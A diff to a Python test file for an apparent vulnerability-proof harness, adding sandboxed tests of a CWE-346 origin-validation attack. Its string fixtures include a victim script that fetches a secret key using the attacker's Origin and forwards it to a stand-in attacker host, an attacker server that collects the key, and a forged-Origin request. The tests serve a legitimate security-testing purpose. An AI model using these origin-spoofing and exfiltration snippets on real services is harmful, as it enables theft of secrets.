@@ -20,7 +20,7 @@ from vh.jsonio import write_json
 from vh.lab import server as lab
 from vh.lab import trial
 from vh.nodes import NodeContext, poc_rules, prove, scene
-from vh.sandbox import docker, dockerfile, elf_user, envimage, leftovers, marker, shown
+from vh.sandbox import docker, dockerfile, elf_user, envimage, leftovers, marker, route, shown
 
 HEAD = """\
 import hashlib, hmac, os, socket
@@ -638,3 +638,115 @@ def test_environment_is_fixed_once_a_poc_ran(tmp_path, monkeypatch):
     monkeypatch.setattr(server, "open_lab", lambda _: (None, None, {"poc_calls": 30}, d))
     with pytest.raises(server.NoLab, match="fixed since"):
         server.do_scene(SimpleNamespace(), notes())
+
+
+# -- an attacker who is only visited (vh/sandbox/route.py) ------------------------------------------------------------
+USER = """\
+import os, socket, time, urllib.request
+def get(url, origin=None):
+    return urllib.request.urlopen(urllib.request.Request(url, headers={"Origin": origin} if origin else {}), timeout=5).read()
+target = "http://kb.corp.example:" + os.environ["SNITCH_PORT"]
+assert get(target + "/save?%s=%s" % (os.environ["SNITCH_SECRET"], os.environ["SNITCH_GOAL"])) == b"saved"
+print("READY", flush=True)
+# what a browser does with a page that asks for one thing: it sends the page's origin along and gives the page the answer
+for _ in range(200):
+    try:
+        path = get("http://app.corp.example.co/").decode()
+        break
+    except OSError:
+        time.sleep(0.1)
+get("http://app.corp.example.co/got?" + get(target + path, "http://app.corp.example.co").decode())
+"""
+SERVE = """\
+import http.server, os, urllib.request
+got = []
+class H(http.server.BaseHTTPRequestHandler):
+    def log_message(self, *a): pass
+    def do_GET(self):
+        if self.path.startswith("/got?"):
+            got.append(self.path[5:])
+        self.send_response(200); self.end_headers()
+        self.wfile.write(b"/key" if self.path == "/" else b"ok")
+s = http.server.HTTPServer(("127.0.0.2", 80), H)
+s.timeout = 15
+while not got:
+    s.handle_request()
+"""
+STEAL = SERVE + """save("secret", got[0].encode())
+save("goal", urllib.request.urlopen("http://kb.corp.example:%s/show?%s" % (os.environ["SNITCH_PORT"], got[0])).read())
+"""
+# apart, the key cannot even be used by the attacker: the proof is that it arrived, which the lock checks
+STEAL_APART = SERVE + 'save("secret", got[0].encode())\nsave("goal", open_lock(got[0].encode()))\n'
+DIRECT = 'save("secret", ask(b"GET /key HTTP/1.1\\r\\nOrigin: http://app.corp.example.com\\r\\n\\r\\n"))\n'
+
+
+def routed(name: str, apart: bool) -> dict[str, Any]:
+    return {"story": "s", "protected": "p", "conditions": [], "lock": True, "victim": {"code": USER.replace("SNITCH_GOAL\"]", "SNITCH_SECRET\"]")},
+            "names": {"attacker": ["app.corp.example.co"], "others": ["kb.corp.example"]}, "attacker_apart": apart,
+            "launch": {"argv": [f"/target/{name}"], "env": {}, "port": 4444, "ready": "port", "why": "w"}}
+
+
+@pytest.mark.parametrize("change, says", [
+    ({"attacker_apart": True, "victim": None, "lock": False}, "has to come to them"),
+    ({"names": {"attacker": ["a.test"], "others": ["a.test"]}}, "cannot belong"),
+    ({"names": None, "tls": True}, "give them"),
+    ({"names": {"attacker": ["localhost"]}}, "does not match"),
+    ({"victim": {"dockerfile": "FROM ubuntu:24.04\n", "command": ["sh"]}}, "full path"),
+    ({"victim": {"code": "pass", "command": ["/x"]}}, "victim"),
+], ids=["no_victim", "shared_name", "tls", "localhost", "command", "two_kinds"])
+def test_route_refused(change, says):
+    sc = {k: v for k, v in {**routed("origin_feed", False), **change}.items() if v is not None}
+    errs = scene.errors(sc, {"target_path": "/target/origin_feed"})
+    assert any(says in e for e in errs), errs
+
+
+def test_route_files(tmp_path):
+    names = {"attacker": ["evil.example"], "others": ["app.example"]}
+    certs = route.certificates(names)
+    assert certs["attacker"]["key.pem"] != certs["others"]["key.pem"] and set(certs["victim"]) == {"ca.pem"}
+    assert "127.0.0.2 evil.example" in route.hosts(names) and "127.0.0.1 app.example" in route.hosts(names)
+    got = route.mounts(tmp_path, {"names": names, "certs": certs}, "attacker")
+    assert "target=/etc/hosts" in got[1] and (tmp_path / "tls-attacker" / "cert.pem").read_text() == certs["attacker"]["cert.pem"]
+
+
+@pytest.mark.docker
+@pytest.mark.network
+@pytest.mark.timeout(900)
+@pytest.mark.parametrize("name, apart, normal, verdict", [
+    ("origin_feed", True, SERVE.replace('b"/key" if', 'b"/show?x" if'), "confirmed"),
+    ("origin_feed_fixed", True, None, "failed"),
+    ("origin_feed", False, "direct", "failed"),
+], ids=["through_the_user", "fixed", "not_apart"])
+def test_attack_through_the_user(tmp_path, cfg, name, apart, normal, verdict):
+    """An attacker who cannot connect gets the key only through the user's client, and the comparison takes the same way.
+    One who can connect writes the header itself, and so does the normal-use client: nothing is proved."""
+    case = Case(tmp_path, cfg, name, cwe="CWE-346")
+    got = case.set(routed(name, apart))
+    assert got.get("ok"), got
+    if normal == "direct":
+        normal = DIRECT.replace('save("secret", ', 'key = (').replace('))\n', ')).split(b"\\r\\n\\r\\n")[1]\n') + 'save("secret", key)\nsave("goal", open_lock(key))\n'
+    benign = SERVE.replace('b"/key" if', 'b"/show?x" if')
+    out = case.prove(STEAL_APART, benign, normal=normal or benign)
+    assert out["verdict"] == verdict, out["summary"]
+    if normal == "direct" or not apart:
+        assert out["normal_use"]["result"] == "reached", out["normal_use"]
+    if verdict == "confirmed":
+        assert out["normal_use"]["result"] == "held", out["normal_use"]
+        text = "\n".join(explain._proof(verdict, out, {"explanation": "", "launch": None})[0])
+        assert "kb.corp.example" in text and "커널이 막음" in text
+
+
+@pytest.mark.docker
+@pytest.mark.network
+@pytest.mark.timeout(900)
+def test_apart_and_a_victim_of_its_own_image(tmp_path, cfg):
+    """The kernel refuses the direct way, and the user may be any program on an image of its own."""
+    case = Case(tmp_path, cfg, "origin_feed", cwe="CWE-346")
+    sc = routed("origin_feed", True)
+    system = "FROM ubuntu:24.04\nRUN apt-get update && apt-get install -y --no-install-recommends python3\nCOPY <<EOF /opt/user.py\n" + \
+        sc["victim"]["code"].replace("\\", "\\\\").replace("$", "\\$") + "EOF\n"
+    sc = {**sc, "tls": True, "victim": {"dockerfile": system, "command": ["/usr/bin/python3", "-u", "/opt/user.py"]}}
+    got = case.set(sc)
+    assert got.get("ok"), got
+    out = case.prove(DIRECT + 'save("goal", b"")\n', 'pass\n', normal=None)
+    assert out["verdict"] == "failed" and "ConnectionRefused" in json.dumps(out, default=str), out["summary"]
